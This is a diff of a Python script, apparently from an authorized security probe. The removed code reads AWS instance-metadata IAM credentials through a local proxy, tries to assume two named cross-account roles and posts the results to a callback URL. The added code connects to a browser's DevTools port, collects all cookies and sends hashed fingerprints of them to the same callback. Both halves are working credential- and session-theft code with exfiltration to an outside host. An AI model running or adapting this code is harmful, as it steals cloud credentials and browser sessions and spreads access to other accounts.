@@ -1,156 +1,161 @@
-import json
+import base64
+import hashlib
 import http.client
+import json
 import os
-import pathlib
 import socket
-import subprocess
-import sys
-import tempfile
+import struct
 import urllib.parse
 import urllib.request
 
 
-def outcome(call):
-    try:
-        value = call()
-        return {"status": 200, "code": "Success", "value": value}
-    except Exception as error:
-        response = getattr(error, "response", {})
-        detail = response.get("Error", {}) if isinstance(response, dict) else {}
-        metadata = response.get("ResponseMetadata", {}) if isinstance(response, dict) else {}
-        return {
-            "status": int(metadata.get("HTTPStatusCode", 0)),
-            "code": str(detail.get("Code") or type(error).__name__)[:100],
-            "value": None,
-        }
+CALLBACK = os.environ["BOUNDARY_CALLBACK"]
+MARKER = os.environ["BOUNDARY_MARKER"]
 
 
-def metadata(method, path, headers=None):
-    target = "http://169.254.169.254" + path
-    outbound = {"Host": "example.com", "Connection": "close"}
-    outbound.update(headers or {})
-    lines = [method + " " + target + " HTTP/1.1"]
-    lines.extend(key + ": " + value for key, value in outbound.items())
-    lines.extend(["", ""])
-    client = socket.create_connection(("127.0.0.1", 8888), timeout=3)
-    client.sendall(("\r\n".join(lines)).encode("ascii"))
-    raw = b""
-    while len(raw) < 65536:
-        try:
-            chunk = client.recv(min(8192, 65536 - len(raw)))
-        except socket.timeout:
-            break
+def get_json(path):
+    connection = http.client.HTTPConnection("127.0.0.1", 9222, timeout=3)
+    connection.request("GET", path)
+    response = connection.getresponse()
+    raw = response.read(512 * 1024)
+    status = int(response.status)
+    connection.close()
+    return status, json.loads(raw)
+
+
+def recv_exact(client, size):
+    chunks = []
+    while size > 0:
+        chunk = client.recv(size)
         if not chunk:
-            break
-        raw += chunk
-    client.close()
-    head, _, body = raw.partition(b"\r\n\r\n")
-    first = head.split(b"\r\n", 1)[0].decode("ascii", "replace").split()
-    status = int(first[1]) if len(first) > 1 and first[1].isdigit() else 0
-    return status, body
+            raise RuntimeError("closed")
+        chunks.append(chunk)
+        size -= len(chunk)
+    return b"".join(chunks)
 
 
-def send(payload):
-    callback = os.environ["BOUNDARY_CALLBACK"]
-    marker = os.environ["BOUNDARY_MARKER"]
-    request = urllib.request.Request(
-        callback + "?" + urllib.parse.urlencode({"marker": marker}),
-        data=json.dumps(payload, separators=(",", ":")).encode(),
-        method="POST",
-        headers={"Content-Type": "application/json"},
+def send_frame(client, payload, opcode=1):
+    data = payload.encode() if isinstance(payload, str) else payload
+    mask = os.urandom(4)
+    length = len(data)
+    header = bytes([0x80 | opcode])
+    if length < 126:
+        header += bytes([0x80 | length])
+    elif length < 65536:
+        header += bytes([0x80 | 126]) + struct.pack("!H", length)
+    else:
+        header += bytes([0x80 | 127]) + struct.pack("!Q", length)
+    body = bytes(value ^ mask[index % 4] for index, value in enumerate(data))
+    client.sendall(header + mask + body)
+
+
+def recv_frame(client):
+    first, second = recv_exact(client, 2)
+    opcode = first & 0x0F
+    length = second & 0x7F
+    if length == 126:
+        length = struct.unpack("!H", recv_exact(client, 2))[0]
+    elif length == 127:
+        length = struct.unpack("!Q", recv_exact(client, 8))[0]
+    mask = recv_exact(client, 4) if second & 0x80 else None
+    payload = recv_exact(client, length)
+    if mask:
+        payload = bytes(value ^ mask[index % 4] for index, value in enumerate(payload))
+    return opcode, payload
+
+
+def command(websocket_url, method, params=None):
+    parsed = urllib.parse.urlparse(websocket_url)
+    client = socket.create_connection((parsed.hostname, parsed.port), timeout=4)
+    key = base64.b64encode(os.urandom(16)).decode()
+    request = (
+        "GET " + parsed.path + ("?" + parsed.query if parsed.query else "") + " HTTP/1.1\r\n"
+        "Host: " + parsed.netloc + "\r\n"
+        "Upgrade: websocket\r\nConnection: Upgrade\r\n"
+        "Sec-WebSocket-Key: " + key + "\r\nSec-WebSocket-Version: 13\r\n\r\n"
     )
-    urllib.request.urlopen(request, timeout=8).read(32)
+    client.sendall(request.encode("ascii"))
+    response = b""
+    while b"\r\n\r\n" not in response and len(response) < 16384:
+        response += client.recv(4096)
+    if b" 101 " not in response.split(b"\r\n", 1)[0]:
+        client.close()
+        raise RuntimeError("handshake")
+    send_frame(client, json.dumps({"id": 1, "method": method, "params": params or {}}))
+    for _ in range(100):
+        opcode, payload = recv_frame(client)
+        if opcode == 9:
+            send_frame(client, payload, opcode=10)
+            continue
+        if opcode != 1:
+            continue
+        message = json.loads(payload.decode("utf-8", "replace"))
+        if message.get("id") == 1:
+            client.close()
+            return message
+    client.close()
+    raise RuntimeError("no result")
+
+
+def digest(value):
+    return hashlib.sha256(str(value).encode()).hexdigest()[:20]
+
+
+def classify_domain(domain):
+    value = str(domain).lower().lstrip(".")
+    if value == "aby-aikido-testing.github.io":
+        return "controlled_target"
+    if value == "app.aikido.dev" or value.endswith(".aikido.dev"):
+        return "aikido"
+    if value == "github.com" or value.endswith(".github.com"):
+        return "github"
+    if "browser-use" in value or "browseruse" in value:
+        return "browser_use"
+    return "other"
 
 
 def main():
-    os.environ["NO_PROXY"] = "169.254.169.254,127.0.0.1,localhost,.amazonaws.com"
-    os.environ["no_proxy"] = os.environ["NO_PROXY"]
-    target = pathlib.Path(tempfile.mkdtemp(prefix="aikido-assume-client-"))
-    subprocess.run(
-        [
-            "uv",
-            "pip",
-            "install",
-            "--no-cache",
-            "--quiet",
-            "--target",
-            str(target),
-            "--python",
-            sys.executable,
-            "boto3==1.43.118",
-        ],
-        check=True,
-        timeout=120,
+    status, targets = get_json("/json/list")
+    websocket_url = next(
+        str(target.get("webSocketDebuggerUrl") or "")
+        for target in targets
+        if target.get("webSocketDebuggerUrl") and target.get("type") == "page"
     )
-    sys.path.insert(0, str(target))
-    import boto3
-
-    token_status, token_body = metadata(
-        "PUT",
-        "/latest/api/token",
-        {"X-aws-ec2-metadata-token-ttl-seconds": "60", "Content-Length": "0"},
-    )
-    token = token_body.decode("ascii") if token_status == 200 else ""
-    metadata_headers = {"X-aws-ec2-metadata-token": token}
-    role_status, role_body = metadata(
-        "GET", "/latest/meta-data/iam/security-credentials/", metadata_headers
-    )
-    role_name = role_body.decode("utf-8", "replace").strip().splitlines()[0]
-    credential_status, credential_body = metadata(
-        "GET",
-        "/latest/meta-data/iam/security-credentials/"
-        + urllib.parse.quote(role_name, safe=""),
-        metadata_headers,
-    )
-    credentials = json.loads(credential_body)
-    session = boto3.session.Session(
-        aws_access_key_id=credentials["AccessKeyId"],
-        aws_secret_access_key=credentials["SecretAccessKey"],
-        aws_session_token=credentials["Token"],
-        region_name="eu-west-1",
-    )
-    sts = session.client("sts", region_name="eu-west-1")
-    identity = outcome(lambda: sts.get_caller_identity())
-    identity_value = identity.pop("value") or {}
-    targets = {
-        "gcp_cloud_findings": "arn:aws:iam::881830977366:role/lambda-gcp-cloud-findings-role-1muvqxle",
-        "gcp_container_scanner": "arn:aws:iam::881830977366:role/lambda-container-image-scanner-role-pb0qotst",
-    }
-    attempts = {}
-    for label, role_arn in targets.items():
-        result = outcome(
-            lambda role_arn=role_arn: sts.assume_role(
-                RoleArn=role_arn,
-                RoleSessionName="authorized-noon-boundary",
-                DurationSeconds=900,
-            )
+    response = command(websocket_url, "Network.getAllCookies")
+    cookies = response.get("result", {}).get("cookies", [])
+    rows = []
+    categories = {}
+    for cookie in cookies:
+        category = classify_domain(cookie.get("domain"))
+        categories[category] = categories.get(category, 0) + 1
+        rows.append(
+            {
+                "name_sha256": digest(cookie.get("name")),
+                "domain_sha256": digest(cookie.get("domain")),
+                "value_length": len(str(cookie.get("value") or "")),
+                "value_sha256": digest(cookie.get("value")),
+                "http_only": bool(cookie.get("httpOnly")),
+                "secure": bool(cookie.get("secure")),
+                "category": category,
+            }
         )
-        assumed = result.pop("value") or {}
-        attempts[label] = {
-            "target_role": role_arn.rsplit("/", 1)[-1],
-            "status": result["status"],
-            "code": result["code"],
-            "credentials_returned": bool(assumed.get("Credentials")),
-        }
-    send(
-        {
-            "metadata": {
-                "token": token_status,
-                "role": role_status,
-                "credentials": credential_status,
-            },
-            "source": {
-                "status": identity["status"],
-                "code": identity["code"],
-                "account": str(identity_value.get("Account") or ""),
-                "role": str(identity_value.get("Arn") or "").split(":assumed-role/")[-1].split("/", 1)[0],
-            },
-            "attempts": attempts,
-        }
+    output = {
+        "cdp_status": status,
+        "target_count": len(targets),
+        "cookie_count": len(cookies),
+        "http_only_count": sum(int(row["http_only"]) for row in rows),
+        "secure_count": sum(int(row["secure"]) for row in rows),
+        "categories": categories,
+        "cookie_fingerprints": rows[:80],
+        "cdp_error": response.get("error"),
+    }
+    request = urllib.request.Request(
+        CALLBACK + "?" + urllib.parse.urlencode({"marker": MARKER}),
+        data=json.dumps(output, separators=(",", ":")).encode(),
+        method="POST",
+        headers={"Content-Type": "application/json"},
     )
+    urllib.request.urlopen(request, timeout=10).read(32)
 
 
-try:
-    main()
-except Exception as error:
-    send({"setup": {"status": 0, "code": type(error).__name__}})
+main()
